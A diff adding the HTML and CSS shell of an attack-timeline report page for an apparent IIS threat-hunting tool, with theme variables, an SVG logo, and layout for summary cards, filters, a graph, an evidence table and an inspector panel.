@@ -1,0 +1,779 @@
+<!DOCTYPE html>
+<html lang="en" data-theme="system">
+<head>
+<meta charset="utf-8">
+<meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'unsafe-inline'; script-src 'unsafe-inline'; img-src data:; base-uri 'none'; form-action 'none'">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>NemesIIS Hunter - Attack timeline</title>
+<style>
+:root {
+  color-scheme: light;
+  --page: #f4f6f9; --surface: #ffffff; --surface-2: #f9fafb; --ink: #191919; --ink-2: #666666;
+  --grid: #e7e7e7; --axis: #c2c2c2; --border: rgba(11,11,11,.10); --edge: #666666; --bridge: #0e7490;
+  --l-ip: #257de0; --l-web: #f47230; --l-refused: #00b894; --l-compiled: #f2a600; --l-cmd: #ee7fac; --l-file: #008a17; --l-alert: #6a4ce2;
+  --on-compiled: #0b0b0b;
+  --rib-strong: #257de0; --rib-mid: #84b9f3;
+  --wm-letters: #012456; --wm-shadow: #012456; --wm-box: #0e7490; --wm-text: #012456; --wm-opacity: .05;
+  --brand-bar: #012456; --brand-yellow: #ffe14d; --brand-cyan: #3bd6f5; --brand-ink: #e6edf3;
+  --good: #0aac23; --warning: #fbb315; --serious: #f18a59; --critical: #dc3c3d;
+}
+@media (prefers-color-scheme: dark) {
+  :root:not([data-theme="light"]) {
+    color-scheme: dark;
+    --page: #0b1424; --surface: #0f1b2d; --surface-2: #13233a; --ink: #e6edf3; --ink-2: #9fb0c3;
+    --grid: #1e2e45; --axis: #34465f; --border: rgba(255,255,255,.10); --edge: #9fb0c3; --bridge: #3bd6f5;
+    --l-ip: #338ced; --l-web: #e76624; --l-refused: #00a888; --l-compiled: #d28e05; --l-cmd: #e24d8b; --l-file: #0aac23; --l-alert: #9887ef;
+    --on-compiled: #ffffff; --rib-strong: #338ced; --rib-mid: #1757ac;
+    --wm-letters: #ffe14d; --wm-shadow: #b8a22e; --wm-box: #3bd6f5; --wm-text: #e6edf3; --wm-opacity: .06;
+  }
+}
+:root[data-theme="dark"] {
+  color-scheme: dark;
+  --page: #0b1424; --surface: #0f1b2d; --surface-2: #13233a; --ink: #e6edf3; --ink-2: #9fb0c3;
+  --grid: #1e2e45; --axis: #34465f; --border: rgba(255,255,255,.10); --edge: #9fb0c3; --bridge: #3bd6f5;
+  --l-ip: #338ced; --l-web: #e76624; --l-refused: #00a888; --l-compiled: #d28e05; --l-cmd: #e24d8b; --l-file: #0aac23; --l-alert: #9887ef;
+  --on-compiled: #ffffff; --rib-strong: #338ced; --rib-mid: #1757ac;
+  --wm-letters: #ffe14d; --wm-shadow: #b8a22e; --wm-box: #3bd6f5; --wm-text: #e6edf3; --wm-opacity: .06;
+}
+* { box-sizing: border-box; }
+html, body { margin: 0; background: var(--page); color: var(--ink); font: 13px/1.45 system-ui, "Segoe UI", sans-serif; }
+button, input, select { font: inherit; color: inherit; }
+.mono { font-family: Consolas, "Courier New", monospace; font-size: 12px; }
+button { background: var(--surface); border: 1px solid var(--border); border-radius: 6px; padding: 4px 10px; cursor: pointer; }
+button:hover { border-color: var(--bridge); }
+button:focus-visible, input:focus-visible, summary:focus-visible, tr:focus-visible { outline: 2px solid var(--bridge); outline-offset: 1px; }
+button[aria-pressed="true"] { background: var(--bridge); border-color: var(--bridge); color: #ffffff; }
+
+/* header: navy in both themes, so the logo keeps its real colors */
+header.brand { background: var(--brand-bar); color: var(--brand-ink); border-bottom: 2px solid var(--brand-cyan); display: flex; align-items: center; gap: 16px; padding: 10px 20px; min-height: 72px;
+  --logo-letters: #ffe14d; --logo-shadow: #b8a22e; --logo-box: #3bd6f5; --logo-text: #e6edf3; -webkit-print-color-adjust: exact; print-color-adjust: exact; }
+header.brand .logo { width: 112px; height: 44px; flex: none; }
+header.brand h1 { margin: 0; font-size: 18px; font-weight: 600; }
+header.brand h1 span { color: var(--brand-yellow); }
+header.brand .sub { color: #9fb0c3; font-size: 12px; }
+header.brand .spacer { flex: 1; }
+header.brand button { white-space: nowrap; background: transparent; color: var(--brand-ink); border-color: rgba(255,255,255,.25); }
+header.brand button[aria-pressed="true"] { background: var(--brand-cyan); color: #012456; border-color: var(--brand-cyan); }
+.seg { display: inline-flex; }
+.seg button { border-radius: 0; }
+.seg button:first-child { border-radius: 6px 0 0 6px; }
+.seg button:last-child { border-radius: 0 6px 6px 0; margin-left: -1px; }
+
+#notice { margin: 12px 20px 0; padding: 8px 12px; border-radius: 6px; border: 1px solid var(--warning); border-left-width: 4px; background: var(--surface); }
+
+/* executive summary */
+#summary { padding: 14px 20px 4px; }
+.cards { display: grid; grid-template-columns: repeat(auto-fit, minmax(170px, 1fr)); gap: 10px; }
+.card { background: var(--surface); border: 1px solid var(--border); border-radius: 8px; padding: 10px 14px; }
+.card .k { color: var(--ink-2); font-size: 12px; }
+.card.wide { grid-column: span 2; }
+.card .v { font-size: 28px; font-weight: 600; line-height: 1.2; }
+.card .v.small { font-size: 15px; font-weight: 600; padding-top: 6px; }
+.card.status { border-left: 4px solid var(--ink-2); }
+.card.status .v { font-size: 17px; padding-top: 4px; }
+.card.lv-good { border-left-color: var(--good); } .card.lv-warning { border-left-color: var(--warning); }
+.card.lv-serious { border-left-color: var(--serious); } .card.lv-critical { border-left-color: var(--critical); }
+.icon { display: inline-block; width: 18px; text-align: center; margin-right: 4px; }
+.lv-good .icon { color: var(--good); } .lv-warning .icon { color: var(--warning); } .lv-serious .icon { color: var(--serious); } .lv-critical .icon { color: var(--critical); }
+details.story { background: var(--surface); border: 1px solid var(--border); border-radius: 8px; padding: 8px 14px; margin-top: 10px; }
+details.story summary { cursor: pointer; font-weight: 600; }
+details.story ol { margin: 8px 0 4px; padding-left: 22px; }
+details.story li { margin: 2px 0; }
+
+/* main area */
+.main { display: grid; grid-template-columns: 260px minmax(0, 1fr); gap: 12px; padding: 12px 20px; align-items: start; }
+.main.inspecting { grid-template-columns: 260px minmax(0, 1fr) 360px; }
+body.no-filters .main { grid-template-columns: minmax(0, 1fr); }
+body.no-filters .main.inspecting { grid-template-columns: minmax(0, 1fr) 360px; }
+body.no-filters #filters { display: none; }
+.panel { background: var(--surface); border: 1px solid var(--border); border-radius: 8px; }
+#filters { padding: 10px 12px; position: sticky; top: 8px; max-height: calc(100vh - 16px); overflow: auto; }
+#filters h3 { font-size: 12px; color: var(--ink-2); margin: 12px 0 4px; font-weight: 600; }
+#filters h3:first-child { margin-top: 0; }
+#filters label { display: flex; align-items: center; gap: 6px; padding: 2px 0; cursor: pointer; }
+#filters label.sub { padding-left: 22px; }
+#filters label.sub2 { padding-left: 40px; font-size: 12px; }
+#filters label .cnt { margin-left: auto; color: var(--ink-2); font-size: 12px; font-variant-numeric: tabular-nums; }
+#filters label.off { opacity: .5; }
+.iprow { display: flex; align-items: center; gap: 6px; }
+.iprow label { flex: 1; min-width: 0; }
+.iprow button.only { background: none; border: 1px solid var(--border); border-radius: 5px; color: var(--ink-2); font-size: 11px; padding: 1px 6px; cursor: pointer; white-space: nowrap; }
+.iprow button.only:hover { color: var(--ink); border-color: var(--ink-2); }
+#filters .sw { width: 12px; height: 12px; border-radius: 3px; flex: none; }
+#filters .reset { margin-top: 12px; width: 100%; }
+.chip { display: inline-block; font-size: 11px; padding: 0 6px; border-radius: 9px; border: 1px solid var(--border); color: var(--ink-2); white-space: nowrap; }
+.chip.lv-good { border-color: var(--good); } .chip.lv-warning { border-color: var(--warning); } .chip.lv-serious { border-color: var(--serious); } .chip.lv-critical { border-color: var(--critical); }
+
+#center { min-width: 0; }
+.toolbar { display: flex; flex-wrap: wrap; align-items: center; gap: 8px; padding: 8px 10px; border-bottom: 1px solid var(--border); }
+.toolbar .lbl { color: var(--ink-2); font-size: 12px; }
+.toolbar .grow { flex: 1; }
+#graphView { position: relative; height: 560px; overflow: hidden; }
+#graphView .watermark { position: absolute; left: 50%; top: 50%; width: 45%; max-width: 640px; transform: translate(-50%, -50%); opacity: var(--wm-opacity); pointer-events: none; z-index: 0;
+  --logo-letters: var(--wm-letters); --logo-shadow: var(--wm-shadow); --logo-box: var(--wm-box); --logo-text: var(--wm-text); }
+#graphView .watermark svg { width: 100%; height: auto; display: block; }
+#graphScroll { position: absolute; inset: 0; overflow: auto; z-index: 1; cursor: grab; }
+#graphScroll.dragging { cursor: grabbing; }
+#labels { position: absolute; left: 0; top: 0; z-index: 2; pointer-events: none; }
+#labels .bg { fill: var(--surface); }
+#labels .clickable { pointer-events: auto; cursor: pointer; }
+[hidden] { display: none !important; }
+#empty { position: absolute; inset: 0; display: flex; align-items: center; justify-content: center; color: var(--ink-2); z-index: 3; text-align: center; padding: 20px; }
+#tableView { max-height: 560px; overflow: auto; }
+table { border-collapse: collapse; width: 100%; }
+th, td { text-align: left; padding: 5px 8px; border-bottom: 1px solid var(--grid); vertical-align: top; }
+th { position: sticky; top: 0; background: var(--surface); color: var(--ink-2); font-weight: 600; font-size: 12px; }
+td { font-variant-numeric: tabular-nums; }
+tbody tr { cursor: pointer; }
+tbody tr:hover { background: var(--surface-2); }
+td .sw { display: inline-block; width: 10px; height: 10px; border-radius: 2px; margin-right: 6px; }
+#legend { display: flex; flex-wrap: wrap; gap: 6px 18px; padding: 10px 12px; border-top: 1px solid var(--border); color: var(--ink-2); font-size: 12px; }
+#legend .row { display: flex; flex-wrap: wrap; gap: 6px 14px; width: 100%; align-items: center; }
+#legend .item { display: inline-flex; align-items: center; gap: 5px; }
+#legend svg { overflow: visible; }
+
+/* graph */
+svg text { font-family: system-ui, "Segoe UI", sans-serif; }
+.lane-sep { stroke: var(--grid); stroke-width: 1; }
+.grp-bg { fill: var(--surface-2); }
+.step-tag, .axis-text, .gap-text, .lane-empty { fill: var(--ink-2); font-size: 11px; }
+.lane-label { fill: var(--ink); font-size: 12px; font-weight: 600; }
+.rib-label { fill: var(--ink-2); font-size: 10px; }
+.axis-line { stroke: var(--axis); }
+.rib-strong { fill: var(--rib-strong); } .rib-mid { fill: var(--rib-mid); } .rib-hint { fill: none; stroke: var(--rib-strong); stroke-width: 1; }
+.node { cursor: pointer; }
+.node .shape { stroke: var(--surface); stroke-width: 2; }
+.n-ip .shape { fill: var(--l-ip); } .n-ip .ring { fill: none; stroke: var(--l-ip); stroke-width: 1.5; }
+.n-web .shape { fill: var(--l-web); } .n-refused .shape { fill: var(--l-refused); } .n-compiled .shape { fill: var(--l-compiled); }
+.n-cmd .shape { fill: var(--l-cmd); } .n-file .shape { fill: var(--l-file); } .n-alert .shape { fill: var(--l-alert); }
+.node .glyph { fill: #ffffff; font-size: 10px; font-weight: 700; pointer-events: none; }
+.n-compiled .glyph { fill: var(--on-compiled); }
+.node .weak { fill: none; stroke: var(--ink-2); stroke-width: 1; stroke-dasharray: 2 2; }
+.node .label { fill: var(--ink); font-size: 11px; }
+.node .chips { fill: var(--ink-2); font-size: 9px; }
+.node .halo { fill: none; stroke: var(--bridge); stroke-width: 3; opacity: 0; }
+.node.sel .halo, .node:hover .halo { opacity: 1; }
+.edge { fill: none; stroke: var(--edge); stroke-width: 1.5; }
+.edge.s2 { stroke-dasharray: 6 4; } .edge.s1 { stroke-dasharray: 2 4; opacity: .55; }
+.edge.bridge { stroke: var(--bridge); stroke-dasharray: 10 4; opacity: 1; }
+.edge.bridge.s1 { stroke-dasharray: 3 4; opacity: .55; }
+.edge.rail { stroke-width: 1; opacity: .6; }
+#graph.dim .edge.rail { opacity: .25; }
+.edge-hit { fill: none; stroke: transparent; stroke-width: 10; }
+.bridge-chip rect { fill: var(--surface); stroke: var(--bridge); stroke-width: 1; }
+.bridge-chip text { fill: var(--bridge); font-size: 10px; font-weight: 700; }
+#graph.dim .node:not(.hl), #graph.dim .edge:not(.hl), #graph.dim .bridge-chip:not(.hl) { opacity: .25; }
+#tip { position: fixed; z-index: 20; pointer-events: none; background: var(--surface); color: var(--ink); border: 1px solid var(--border); border-radius: 6px; padding: 6px 9px; max-width: 360px; box-shadow: 0 4px 14px rgba(0,0,0,.18); font-size: 12px; }
+#tip .t { color: var(--ink-2); }
+
+/* inspector */
+#inspector { padding: 12px 14px; position: sticky; top: 8px; max-height: calc(100vh - 16px); overflow: auto; }
+#inspector .head { display: flex; align-items: center; gap: 8px; }
+#inspector .head .close { margin-left: auto; }
+#inspector h2 { font-size: 16px; margin: 8px 0 2px; overflow-wrap: anywhere; }
+#inspector h4 { margin: 14px 0 4px; font-size: 12px; color: var(--ink-2); font-weight: 600; }
+#inspector dl { margin: 0; display: grid; grid-template-columns: 110px minmax(0, 1fr); gap: 3px 8px; }
+#inspector dt { color: var(--ink-2); }
+#inspector dd { margin: 0; overflow-wrap: anywhere; white-space: pre-line; }
+#inspector .box { background: var(--surface-2); border: 1px solid var(--border); border-radius: 6px; padding: 6px 8px; max-height: 16em; overflow: auto; white-space: pre-wrap; overflow-wrap: anywhere; }
+#inspector a { color: var(--bridge); cursor: pointer; text-decoration: underline; }
+#inspector .copy { font-size: 11px; padding: 1px 6px; margin-left: 6px; }
+.lanechip { display: inline-flex; align-items: center; gap: 6px; font-size: 12px; color: var(--ink-2); }
+body.manager .analyst-only { display: none !important; }
+footer { padding: 6px 20px 20px; color: var(--ink-2); font-size: 12px; }
+.print-only { display: none; }
+
+@media (max-width: 1279px) {
+  .main, .main.inspecting { grid-template-columns: minmax(0, 1fr); }
+  #filters { position: fixed; left: 0; top: 0; bottom: 0; width: 280px; max-height: none; z-index: 30; border-radius: 0; box-shadow: 4px 0 20px rgba(0,0,0,.25); }
+  body:not(.filters-open) #filters { display: none; }
+  #inspector { position: fixed; right: 0; top: 0; bottom: 0; width: 360px; max-height: none; z-index: 30; border-radius: 0; box-shadow: -4px 0 20px rgba(0,0,0,.25); }
+}
+@media print {
+  @page { size: A4 landscape; margin: 12mm; }
+  :root, :root[data-theme="dark"] {
+    color-scheme: light; --page: #ffffff; --surface: #ffffff; --surface-2: #f4f6f9; --ink: #191919; --ink-2: #555555; --grid: #dddddd; --axis: #bbbbbb;
+    --border: rgba(11,11,11,.18); --edge: #555555; --bridge: #0e7490;
+    --l-ip: #257de0; --l-web: #f47230; --l-refused: #00b894; --l-compiled: #f2a600; --l-cmd: #ee7fac; --l-file: #008a17; --l-alert: #6a4ce2; --on-compiled: #0b0b0b;
+    --rib-strong: #257de0; --rib-mid: #84b9f3; --wm-letters: #012456; --wm-shadow: #012456; --wm-box: #0e7490; --wm-text: #012456; --wm-opacity: .07;
+  }
+  body { -webkit-print-color-adjust: exact; print-color-adjust: exact; }
+  .no-print, #filters, #inspector, .toolbar, #labels, #tip, header.brand button, header.brand .seg { display: none !important; }
+  .main, .main.inspecting { display: block; padding: 0; }
+  #summary { padding: 8px 0; break-after: page; }
+  details.story > *:not(summary) { display: block; }
+  #graphView { height: auto; overflow: visible; break-inside: avoid; }
+  #graphScroll { position: static; overflow: visible; }
+  #graph { width: 100% !important; height: auto !important; }
+  #graphView .watermark { position: absolute; }
+  #tableView { display: block !important; max-height: none; overflow: visible; break-before: page; }
+  th { position: static; }
+  .print-only { display: block; }
+  footer { padding: 6px 0; }
+}
+@media (prefers-reduced-motion: no-preference) { .node, .edge { transition: opacity .15s; } }
+</style>
+</head>
+<body>
+<svg width="0" height="0" style="position:absolute" aria-hidden="true">
+<symbol id="nh-logo" viewBox="0 0 728 288">
+
+<rect x="27.33" y="30.67" width="673.33" height="226.67" fill="none" style="stroke:var(--logo-box)" stroke-width="1.5"/>
+<rect x="30.67" y="37.33" width="666.67" height="213.33" fill="none" style="stroke:var(--logo-box)" stroke-width="1.5"/>
+<g style="fill:var(--logo-letters)" shape-rendering="crispEdges"><rect x="54" y="64" width="30" height="20"/><rect x="124" y="64" width="20" height="20"/><rect x="154" y="64" width="70" height="20"/><rect x="234" y="64" width="30" height="20"/><rect x="304" y="64" width="30" height="20"/><rect x="344" y="64" width="70" height="20"/><rect x="424" y="64" width="70" height="20"/><rect x="514" y="64" width="20" height="20"/><rect x="554" y="64" width="20" height="20"/><rect x="594" y="64" width="70" height="20"/><rect x="54" y="84" width="40" height="20"/><rect x="124" y="84" width="20" height="20"/><rect x="154" y="84" width="20" height="20"/><rect x="234" y="84" width="40" height="20"/><rect x="294" y="84" width="40" height="20"/><rect x="344" y="84" width="20" height="20"/><rect x="424" y="84" width="20" height="20"/><rect x="514" y="84" width="20" height="20"/><rect x="554" y="84" width="20" height="20"/><rect x="594" y="84" width="20" height="20"/><rect x="54" y="104" width="20" height="20"/><rect x="84" y="104" width="20" height="20"/><rect x="124" y="104" width="20" height="20"/><rect x="154" y="104" width="50" height="20"/><rect x="234" y="104" width="20" height="20"/><rect x="264" y="104" width="40" height="20"/><rect x="314" y="104" width="20" height="20"/><rect x="344" y="104" width="50" height="20"/><rect x="424" y="104" width="70" height="20"/><rect x="514" y="104" width="20" height="20"/><rect x="554" y="104" width="20" height="20"/><rect x="594" y="104" width="70" height="20"/><rect x="54" y="124" width="20" height="20"/><rect x="94" y="124" width="20" height="20"/><rect x="124" y="124" width="20" height="20"/><rect x="154" y="124" width="20" height="20"/><rect x="234" y="124" width="20" height="20"/><rect x="274" y="124" width="20" height="20"/><rect x="314" y="124" width="20" height="20"/><rect x="344" y="124" width="20" height="20"/><rect x="474" y="124" width="20" height="20"/><rect x="514" y="124" width="20" height="20"/><rect x="554" y="124" width="20" height="20"/><rect x="644" y="124" width="20" height="20"/><rect x="54" y="144" width="20" height="20"/><rect x="104" y="144" width="40" height="20"/><rect x="154" y="144" width="70" height="20"/><rect x="234" y="144" width="20" height="20"/><rect x="314" y="144" width="20" height="20"/><rect x="344" y="144" width="70" height="20"/><rect x="424" y="144" width="70" height="20"/><rect x="514" y="144" width="20" height="20"/><rect x="554" y="144" width="20" height="20"/><rect x="594" y="144" width="70" height="20"/></g>
+<path d="M84 70.67L90.67 70.67L90.67 84M84 77.33L87.33 77.33L87.33 84M144 70.67L150.67 70.67L150.67 84M144 77.33L147.33 77.33L147.33 84M224 70.67L230.67 70.67L230.67 84M224 77.33L227.33 77.33L227.33 84M264 70.67L270.67 70.67L270.67 84M264 77.33L267.33 77.33L267.33 84M334 70.67L340.67 70.67L340.67 84M334 77.33L337.33 77.33L337.33 84M414 70.67L420.67 70.67L420.67 84M414 77.33L417.33 77.33L417.33 84M494 70.67L500.67 70.67L500.67 84M494 77.33L497.33 77.33L497.33 84M534 70.67L540.67 70.67L540.67 84M534 77.33L537.33 77.33L537.33 84M574 70.67L580.67 70.67L580.67 84M574 77.33L577.33 77.33L577.33 84M664 70.67L670.67 70.67L670.67 84M664 77.33L667.33 77.33L667.33 84M94 90.67L100.67 90.67L100.67 104M94 97.33L97.33 97.33L97.33 104M147.33 84L147.33 104M150.67 84L150.67 104M177.33 104L177.33 90.67L184 90.67M180.67 104L180.67 97.33L184 97.33M184 90.67L194 90.67M184 97.33L194 97.33M194 90.67L204 90.67M194 97.33L204 97.33M204 90.67L214 90.67M204 97.33L214 97.33M214 90.67L224 90.67M214 97.33L224 97.33M230.67 84L230.67 97.33L224 97.33M227.33 84L227.33 90.67L224 90.67M274 90.67L280.67 90.67L280.67 104M274 97.33L277.33 97.33L277.33 104M337.33 84L337.33 104M340.67 84L340.67 104M367.33 104L367.33 90.67L374 90.67M370.67 104L370.67 97.33L374 97.33M374 90.67L384 90.67M374 97.33L384 97.33M384 90.67L394 90.67M384 97.33L394 97.33M394 90.67L404 90.67M394 97.33L404 97.33M404 90.67L414 90.67M404 97.33L414 97.33M420.67 84L420.67 97.33L414 97.33M417.33 84L417.33 90.67L414 90.67M447.33 104L447.33 90.67L454 90.67M450.67 104L450.67 97.33L454 97.33M454 90.67L464 90.67M454 97.33L464 97.33M464 90.67L474 90.67M464 97.33L474 97.33M474 90.67L484 90.67M474 97.33L484 97.33M484 90.67L494 90.67M484 97.33L494 97.33M500.67 84L500.67 97.33L494 97.33M497.33 84L497.33 90.67L494 90.67M537.33 84L537.33 104M540.67 84L540.67 104M577.33 84L577.33 104M580.67 84L580.67 104M617.33 104L617.33 90.67L624 90.67M620.67 104L620.67 97.33L624 97.33M624 90.67L634 90.67M624 97.33L634 97.33M634 90.67L644 90.67M634 97.33L644 97.33M644 90.67L654 90.67M644 97.33L654 97.33M654 90.67L664 90.67M654 97.33L664 97.33M670.67 84L670.67 97.33L664 97.33M667.33 84L667.33 90.67L664 90.67M77.33 124L77.33 110.67L84 110.67M80.67 124L80.67 117.33L84 117.33M104 110.67L110.67 110.67L110.67 124M104 117.33L107.33 117.33L107.33 124M147.33 104L147.33 124M150.67 104L150.67 124M204 110.67L210.67 110.67L210.67 124M204 117.33L207.33 117.33L207.33 124M257.33 124L257.33 110.67L264 110.67M260.67 124L260.67 117.33L264 117.33M307.33 124L307.33 110.67L314 110.67M310.67 124L310.67 117.33L314 117.33M337.33 104L337.33 124M340.67 104L340.67 124M394 110.67L400.67 110.67L400.67 124M394 117.33L397.33 117.33L397.33 124M494 110.67L500.67 110.67L500.67 124M494 117.33L497.33 117.33L497.33 124M537.33 104L537.33 124M540.67 104L540.67 124M577.33 104L577.33 124M580.67 104L580.67 124M664 110.67L670.67 110.67L670.67 124M664 117.33L667.33 117.33L667.33 124M77.33 124L77.33 144M80.67 124L80.67 144M87.33 124L87.33 137.33L94 137.33M90.67 124L90.67 130.67L94 130.67M114 130.67L120.67 130.67L120.67 144M114 137.33L117.33 137.33L117.33 144M147.33 124L147.33 144M150.67 124L150.67 144M177.33 144L177.33 130.67L184 130.67M180.67 144L180.67 137.33L184 137.33M184 130.67L194 130.67M184 137.33L194 137.33M194 130.67L204 130.67M194 137.33L204 137.33M210.67 124L210.67 137.33L204 137.33M207.33 124L207.33 130.67L204 130.67M257.33 124L257.33 144M260.67 124L260.67 144M267.33 124L267.33 137.33L274 137.33M270.67 124L270.67 130.67L274 130.67M297.33 144L297.33 130.67L304 130.67M300.67 144L300.67 137.33L304 137.33M310.67 124L310.67 137.33L304 137.33M307.33 124L307.33 130.67L304 130.67M337.33 124L337.33 144M340.67 124L340.67 144M367.33 144L367.33 130.67L374 130.67M370.67 144L370.67 137.33L374 137.33M374 130.67L384 130.67M374 137.33L384 137.33M384 130.67L394 130.67M384 137.33L394 137.33M400.67 124L400.67 137.33L394 137.33M397.33 124L397.33 130.67L394 130.67M427.33 124L427.33 137.33L434 137.33M430.67 124L430.67 130.67L434 130.67M434 130.67L444 130.67M434 137.33L444 137.33M444 130.67L454 130.67M444 137.33L454 137.33M454 130.67L464 130.67M454 137.33L464 137.33M464 130.67L474 130.67M464 137.33L474 137.33M497.33 124L497.33 144M500.67 124L500.67 144M537.33 124L537.33 144M540.67 124L540.67 144M577.33 124L577.33 144M580.67 124L580.67 144M597.33 124L597.33 137.33L604 137.33M600.67 124L600.67 130.67L604 130.67M604 130.67L614 130.67M604 137.33L614 137.33M614 130.67L624 130.67M614 137.33L624 137.33M624 130.67L634 130.67M624 137.33L634 137.33M634 130.67L644 130.67M634 137.33L644 137.33M667.33 124L667.33 144M670.67 124L670.67 144M77.33 144L77.33 164M80.67 144L80.67 164M97.33 144L97.33 157.33L104 157.33M100.67 144L100.67 150.67L104 150.67M147.33 144L147.33 164M150.67 144L150.67 164M224 150.67L230.67 150.67L230.67 164M224 157.33L227.33 157.33L227.33 164M257.33 144L257.33 164M260.67 144L260.67 164M277.33 144L277.33 157.33L284 157.33M280.67 144L280.67 150.67L284 150.67M284 150.67L294 150.67M284 157.33L294 157.33M300.67 144L300.67 157.33L294 157.33M297.33 144L297.33 150.67L294 150.67M337.33 144L337.33 164M340.67 144L340.67 164M414 150.67L420.67 150.67L420.67 164M414 157.33L417.33 157.33L417.33 164M497.33 144L497.33 164M500.67 144L500.67 164M537.33 144L537.33 164M540.67 144L540.67 164M577.33 144L577.33 164M580.67 144L580.67 164M667.33 144L667.33 164M670.67 144L670.67 164M57.33 164L57.33 177.33L64 177.33M60.67 164L60.67 170.67L64 170.67M64 170.67L74 170.67M64 177.33L74 177.33M80.67 164L80.67 177.33L74 177.33M77.33 164L77.33 170.67L74 170.67M107.33 164L107.33 177.33L114 177.33M110.67 164L110.67 170.67L114 170.67M114 170.67L124 170.67M114 177.33L124 177.33M124 170.67L134 170.67M124 177.33L134 177.33M134 170.67L144 170.67M134 177.33L144 177.33M150.67 164L150.67 177.33L144 177.33M147.33 164L147.33 170.67L144 170.67M157.33 164L157.33 177.33L164 177.33M160.67 164L160.67 170.67L164 170.67M164 170.67L174 170.67M164 177.33L174 177.33M174 170.67L184 170.67M174 177.33L184 177.33M184 170.67L194 170.67M184 177.33L194 177.33M194 170.67L204 170.67M194 177.33L204 177.33M204 170.67L214 170.67M204 177.33L214 177.33M214 170.67L224 170.67M214 177.33L224 177.33M230.67 164L230.67 177.33L224 177.33M227.33 164L227.33 170.67L224 170.67M237.33 164L237.33 177.33L244 177.33M240.67 164L240.67 170.67L244 170.67M244 170.67L254 170.67M244 177.33L254 177.33M260.67 164L260.67 177.33L254 177.33M257.33 164L257.33 170.67L254 170.67M317.33 164L317.33 177.33L324 177.33M320.67 164L320.67 170.67L324 170.67M324 170.67L334 170.67M324 177.33L334 177.33M340.67 164L340.67 177.33L334 177.33M337.33 164L337.33 170.67L334 170.67M347.33 164L347.33 177.33L354 177.33M350.67 164L350.67 170.67L354 170.67M354 170.67L364 170.67M354 177.33L364 177.33M364 170.67L374 170.67M364 177.33L374 177.33M374 170.67L384 170.67M374 177.33L384 177.33M384 170.67L394 170.67M384 177.33L394 177.33M394 170.67L404 170.67M394 177.33L404 177.33M404 170.67L414 170.67M404 177.33L414 177.33M420.67 164L420.67 177.33L414 177.33M417.33 164L417.33 170.67L414 170.67M427.33 164L427.33 177.33L434 177.33M430.67 164L430.67 170.67L434 170.67M434 170.67L444 170.67M434 177.33L444 177.33M444 170.67L454 170.67M444 177.33L454 177.33M454 170.67L464 170.67M454 177.33L464 177.33M464 170.67L474 170.67M464 177.33L474 177.33M474 170.67L484 170.67M474 177.33L484 177.33M484 170.67L494 170.67M484 177.33L494 177.33M500.67 164L500.67 177.33L494 177.33M497.33 164L497.33 170.67L494 170.67M517.33 164L517.33 177.33L524 177.33M520.67 164L520.67 170.67L524 170.67M524 170.67L534 170.67M524 177.33L534 177.33M540.67 164L540.67 177.33L534 177.33M537.33 164L537.33 170.67L534 170.67M557.33 164L557.33 177.33L564 177.33M560.67 164L560.67 170.67L564 170.67M564 170.67L574 170.67M564 177.33L574 177.33M580.67 164L580.67 177.33L574 177.33M577.33 164L577.33 170.67L574 170.67M597.33 164L597.33 177.33L604 177.33M600.67 164L600.67 170.67L604 170.67M604 170.67L614 170.67M604 177.33L614 177.33M614 170.67L624 170.67M614 177.33L624 177.33M624 170.67L634 170.67M624 177.33L634 177.33M634 170.67L644 170.67M634 177.33L644 177.33M644 170.67L654 170.67M644 177.33L654 177.33M654 170.67L664 170.67M654 177.33L664 177.33M670.67 164L670.67 177.33L664 177.33M667.33 164L667.33 170.67L664 170.67" fill="none" style="fill:none;stroke:var(--logo-shadow)" stroke-width="1.5"/>
+<text x="364" y="218" text-anchor="middle" textLength="440" lengthAdjust="spacingAndGlyphs" font-family="Consolas,'Courier New',monospace" font-size="16" style="fill:var(--logo-text)" xml:space="preserve">H U N T E R   &#8226;   CVE-2026-142748   &#8226;   v4.1</text>
+</symbol>
+</svg>
+<header class="brand">
+  <svg class="logo" viewBox="0 0 728 288" role="img" aria-label="NemesIIS Hunter"><use href="#nh-logo"/></svg>
+  <div>
+    <h1>Attack timeline <span id="hostName"></span></h1>
+    <div class="sub" id="runLine"></div>
+  </div>
+  <div class="spacer"></div>
+  <div class="seg" role="group" aria-label="View">
+    <button type="button" id="vManager" aria-pressed="false">Manager view</button>
+    <button type="button" id="vAnalyst" aria-pressed="true">Analyst view</button>
+  </div>
+  <button type="button" id="themeBtn" title="Change the color theme">Theme: System</button>
+  <button type="button" id="printBtn" title="Print, or save as PDF">Print / PDF</button>
+</header>
+<div id="notice" hidden></div>
+<section id="summary" aria-label="Executive summary">
+  <div class="cards" id="cards"></div>
+  <details class="story" id="story"><summary>What happened</summary><ol id="storyList"></ol></details>
+</section>
+<div class="main" id="main">
+  <aside id="filters" class="panel" aria-label="Filters"></aside>
+  <section id="center" class="panel">
+    <div class="toolbar">
+      <button type="button" id="filtersBtn" class="no-print">Filters</button>
+      <span class="lbl">Show:</span>
+      <span class="seg" role="group" aria-label="Presets">
+        <button type="button" data-preset="all">Show all</button>
+        <button type="button" data-preset="core">Core attack chain</button>
+        <button type="button" data-preset="webfiles">Web + file changes</button>
+      </span>
+      <span class="grow"></span>
+      <span class="seg" role="group" aria-label="Zoom">
+        <button type="button" id="zOut" title="Zoom out">&minus;</button>
+        <button type="button" id="zFit" title="Fit to width">Fit</button>
+        <button type="button" id="z100" title="Actual size">100%</button>
+        <button type="button" id="zIn" title="Zoom in">+</button>
+      </span>
+      <span class="seg" role="group" aria-label="Tabs">
+        <button type="button" id="tGraph" aria-pressed="true">Graph</button>
+        <button type="button" id="tTable" aria-pressed="false">Evidence table</button>
+      </span>
+    </div>
+    <div id="graphView">
+      <div class="watermark" aria-hidden="true"><svg viewBox="0 0 728 288"><use href="#nh-logo"/></svg></div>
+      <div id="graphScroll"><svg id="graph" role="img" aria-label="Attack timeline graph. The Evidence table tab has the same items as a table."></svg></div>
+      <svg id="labels" aria-hidden="true"></svg>
+      <div id="empty" hidden></div>
+    </div>
+    <div id="tableView" hidden></div>
+    <div id="legend" aria-label="Legend"></div>
+  </section>
+  <aside id="inspector" class="panel" hidden aria-label="Details of the selected item"></aside>
+</div>
+<footer><div id="caveat"></div><div class="print-only" id="printLine"></div></footer>
+<div id="tip" hidden></div>
